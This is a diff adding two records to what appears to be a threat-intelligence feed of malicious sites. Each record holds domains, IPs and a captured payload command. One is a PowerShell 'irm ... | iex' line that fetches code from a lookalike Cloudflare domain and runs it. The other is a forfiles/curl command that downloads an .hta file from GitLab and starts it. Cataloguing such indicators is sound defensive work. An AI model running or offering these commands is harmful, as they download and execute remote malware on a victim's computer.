@@ -247,5 +247,50 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxinn7ht05bx0oml7ovo5ddh",
     "ScannedAt": "2026-12-11T07:18:52.165000+00:00"
+  },
+  {
+    "UrlDomain": "starkatak.se",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "base.gateway.tenderly.co"
+    ],
+    "PayloadUrl": [
+      "https://cloflare-codes.beer/46ec41911a16200f",
+      "http://timelevel12.com/big"
+    ],
+    "IP": [
+      "160.153.0.61"
+    ],
+    "Related": [
+      {
+        "Value": "https://base.gateway.tenderly.co",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'cloflare-codes.beer/46ec41911a16200f'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://cloflare-codes.beer/46ec41911a16200f"
+    ],
+    "ReportId": "cmxj0s72n05pz0omlynjam8gy",
+    "ScannedAt": "2026-12-11T13:26:39.878000+00:00"
+  },
+  {
+    "UrlDomain": "www.boletorganicwines.com",
+    "DeliveryUrl": [
+      "gitlab.com"
+    ],
+    "PayloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "IP": [
+      "159.69.178.148"
+    ],
+    "Related": [],
+    "Payload": "forfiles /m explorer.exe /p %SystemRoot% /c \"cmd /c pushd %TEMP% && curl --silent --output pleiscour.hta https://gitlab[.]com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main && start pleiscour.hta\"",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/api/v4/projects/89934537/repository/files/pleiscour.yhm/raw?ref=main"
+    ],
+    "ReportId": "cmxj0rkcs05p30omll6ni6z5f",
+    "ScannedAt": "2026-12-11T13:26:10.470000+00:00"
   }
 ]
